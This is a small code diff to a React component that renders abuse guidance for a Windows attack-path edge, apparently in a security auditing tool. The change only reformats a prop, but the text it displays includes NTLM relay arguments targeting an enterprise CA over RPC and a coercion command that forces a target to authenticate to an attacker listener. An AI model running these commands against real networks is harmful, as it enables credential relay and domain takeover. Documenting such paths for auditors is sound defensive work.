@@ -29,7 +29,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = () => {
                 To relay to the enterprise CA via RPC and enroll a certificate, specify the RPC endpoint as the target
                 and use the following arguments:
             </Typography>
-            <Typography component={'pre'}>
+            <Typography component='pre'>
                 {'-t rpc://<CA_IP> -rpc-mode ICPR -icpr-ca-name <CA_NAME> -smb2support'}
             </Typography>
             <Typography variant='body1'>2. Coerce the Target Computer</Typography>
@@ -46,7 +46,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = () => {
                 relevant SMB coercion techniques. Success depends on the prerequisites for at least one technique being
                 met.
             </Typography>
-            <Typography component={'pre'}>
+            <Typography component='pre'>
                 {
                     'manticore-coercer coerce -t <target> -u <user> -p <pass> -d <domain> -l <listener-ip> --always-continue --path-type smb'
                 }
